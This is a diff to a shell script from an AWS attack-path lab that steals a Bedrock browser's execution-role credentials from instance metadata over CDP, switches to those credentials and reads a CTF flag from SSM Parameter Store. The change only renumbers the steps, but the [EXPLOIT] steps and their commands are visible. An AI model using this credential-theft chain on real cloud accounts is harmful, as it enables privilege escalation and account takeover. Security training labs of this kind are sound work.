@@ -329,8 +329,8 @@ echo -e "${GREEN}✓ Browser session started — CDP WebSocket URL obtained${NC}
 # AWS checks when Playwright authenticates the WebSocket upgrade (SigV4 signed headers).
 # It is not a separate API call — the URL returned by StartBrowserSession is used directly.
 
-# Step 10: Write the Python credential-extraction script
-echo -e "${YELLOW}Step 10: Writing CDP/Playwright credential extraction script${NC}"
+# Step 9: Write the Python credential-extraction script
+echo -e "${YELLOW}Step 9: Writing CDP/Playwright credential extraction script${NC}"
 echo "Writing Python script to: $PYTHON_SCRIPT"
 
 cat > "$PYTHON_SCRIPT" << 'PYTHON_EOF'
@@ -480,8 +480,8 @@ PYTHON_EOF
 chmod +x "$PYTHON_SCRIPT"
 echo -e "${GREEN}✓ Credential extraction script written${NC}\n"
 
-# [EXPLOIT] Step 11: Execute the Python script to steal MMDS credentials via CDP
-echo -e "${YELLOW}Step 11: Connecting to browser over CDP and extracting MMDS credentials${NC}"
+# [EXPLOIT] Step 10: Execute the Python script to steal MMDS credentials via CDP
+echo -e "${YELLOW}Step 10: Connecting to browser over CDP and extracting MMDS credentials${NC}"
 use_starting_creds
 export AWS_REGION=$AWS_REGION
 export AWS_DEFAULT_REGION="$AWS_REGION"
@@ -521,8 +521,8 @@ echo -e "${GREEN}✓ Successfully extracted execution role credentials from IMDS
 # Remove the temporary script now that it has been executed
 rm -f "$PYTHON_SCRIPT"
 
-# [EXPLOIT] Step 12: Switch to the extracted execution role credentials
-echo -e "${YELLOW}Step 12: Switching to extracted execution role credentials${NC}"
+# [EXPLOIT] Step 11: Switch to the extracted execution role credentials
+echo -e "${YELLOW}Step 11: Switching to extracted execution role credentials${NC}"
 # These are the browser's execution role temporary credentials stolen from IMDS via CDP.
 export AWS_ACCESS_KEY_ID="$EXTRACTED_ACCESS_KEY"
 export AWS_SECRET_ACCESS_KEY="$EXTRACTED_SECRET_KEY"
@@ -542,14 +542,12 @@ else
 fi
 echo ""
 
-# [EXPLOIT] Step 13: Escalation is proven by the CTF flag capture step
-echo -e "${YELLOW}Step 13: Escalation proven by CTF flag capture below${NC}"
 echo ""
 
-# [EXPLOIT] Step 14: Capture the CTF flag
+# [EXPLOIT] Step 12: Capture the CTF flag
 # The stolen execution role credentials carry AdministratorAccess, which grants ssm:GetParameter.
 # No extra permissions or credential switches are needed.
-echo -e "${YELLOW}Step 14: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 12: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/bedrock-007-to-admin"
 
 show_attack_cmd "Attacker (stolen role)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
